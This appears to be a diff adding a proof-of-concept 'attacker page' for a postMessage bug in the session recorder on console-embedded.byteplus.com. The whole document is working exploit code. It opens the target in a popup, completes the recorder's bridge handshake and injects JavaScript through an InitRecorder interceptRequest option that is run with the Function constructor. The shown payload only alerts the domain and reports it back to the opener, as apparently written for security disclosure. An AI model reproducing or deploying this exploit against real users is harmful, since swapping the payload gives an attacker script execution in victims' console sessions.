@@ -1,0 +1,52 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>Attacker page: recorder bridge on console-embedded</title></head>
+<body style="font-family:sans-serif;padding:2em">
+<h1>Attacker page (another origin)</h1>
+<p>Demonstrates: this page makes console-embedded.byteplus.com run alert(document.domain) through the session recorder's message listener. It reads no account data and stores nothing. Use your own test account.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log" style="white-space:pre-wrap;font-size:1.1em"></pre>
+<script>
+var ORIGIN = 'https://console-embedded.byteplus.com';
+var TARGET = ORIGIN + '/datafinder/project/2428400/event-analysis';
+function injected(attacker) {
+  alert(document.domain);
+  window.opener.postMessage({ poc: 1, ranOn: location.href, domain: document.domain }, attacker);
+}
+var MAIN = 'return (' + injected + ')(' + JSON.stringify(location.origin) + ')';
+var INTERCEPT = '(' + function (code) {
+  var P = RecordingManagerImpl.prototype, on = P.on, done = false;
+  P.on = function (ev, fn) {
+    if (typeof fn === 'function' && !done) {
+      done = true;
+      var F = fn.constructor.constructor;
+      new F(code).then(function (g) { return g(); });
+    }
+    return on.call(this, ev, fn);
+  };
+  return function (p, h) { return { path: p, headers: h }; };
+} + ')(' + JSON.stringify(MAIN) + ')';
+var log = document.getElementById('log'), w, timer, started;
+function say(s) { log.textContent += s + '\n'; }
+function send(type, payload) {
+  w.postMessage({ topic: 'bytereplay.bridging', message: { type: type, payload: payload || {} } }, ORIGIN);
+}
+window.addEventListener('message', function (e) {
+  if (e.origin !== ORIGIN || e.source !== w || !e.data) return;
+  if (e.data.poc) { say('Received from ' + e.origin + '\nranOn: ' + e.data.ranOn + '\ndomain: ' + e.data.domain); return; }
+  if (e.data.topic === 'bytereplay.bridging' && e.data.message.type === 'internal.connected' && !started) {
+    started = true; clearInterval(timer);
+    say(e.origin + ' answered internal.connected to ' + location.origin);
+    send('InitRecorder', { options: { interceptRequest: INTERCEPT } });
+    say('sent InitRecorder');
+    setTimeout(function () { send('StartRecording', { parent: 'x', refType: 'iframe', meta: {} }); say('sent StartRecording'); }, 300);
+  }
+});
+document.getElementById('go').onclick = function () {
+  w = window.open(TARGET, '_blank'); started = false; log.textContent = '';
+  if (!w) return say('popup blocked');
+  say('opened ' + TARGET); clearInterval(timer);
+  timer = setInterval(function () { send('internal.handshake'); }, 300);
+};
+</script>
+</body></html>
